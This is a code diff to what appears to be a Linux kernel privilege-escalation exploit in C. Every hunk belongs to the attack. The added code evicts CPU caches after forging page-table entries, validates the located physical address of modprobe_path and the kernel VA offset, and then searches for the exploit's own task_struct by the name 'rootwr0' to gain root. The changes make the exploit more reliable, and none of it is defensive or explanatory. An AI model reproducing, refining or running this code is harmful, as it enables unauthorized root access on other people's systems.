@@ -1468,7 +1468,12 @@ static uint32_t retarget(uint64_t base)
                          + (uint64_t)i * 8;
         js[i - 1].val = PTE(base + (uint64_t)i * 0x1000);
     }
-    return chain_run(js, 511, 10000);
+    uint32_t rc = chain_run(js, 511, 10000);
+    /* Evict CPU caches on CPU0 (same CPU as child): without this the child's
+     * page-table walk can reuse cached old PTE lines (e.g. entry1 still pointing
+     * at 0x3581000 left over from bsearch verify) and misread a stale mapping. */
+    child_evict();
+    return rc;
 }
 
 static uint64_t fast_page_valid = ~0ull;
@@ -2336,6 +2341,12 @@ int main(int argc, char **argv)
                 printf("[-] a%d: modprobe_path string not found\n", a);
                 goto next;
             }
+            if ((mp_phys & 0xfffull) != 0x8acull) {
+                printf("[-] a%d: implausible modprobe_path phys %llx (bad in-page offset), skip safely\n",
+                       a, (unsigned long long)mp_phys);
+                log_sync();
+                goto next;
+            }
             uint64_t text_phys = mp_phys - (MODPROBE_PATH_VA - TEXT_VA);
             printf("[*] a%d: modprobe_path phys %llx -> _text phys %llx\n", a,
                    (unsigned long long)mp_phys, (unsigned long long)text_phys);
@@ -2349,6 +2360,12 @@ int main(int argc, char **argv)
                 goto next;
             }
             printf("[*] a%d: memstart_addr=%llx\n", a, (unsigned long long)ms);
+            if ((ms >> 48) != 0xffffull || (ms & 0xffffffull) != 0ull) {
+                printf("[-] a%d: implausible kernel VA offset %llx, skip safely (no wild writes)\n",
+                       a, (unsigned long long)ms);
+                log_sync();
+                goto next;
+            }
 
             /* Find our task_struct by its comm "rootwr0" (prctl name). */
             static const unsigned char comm_needle[] = "rootwr0";
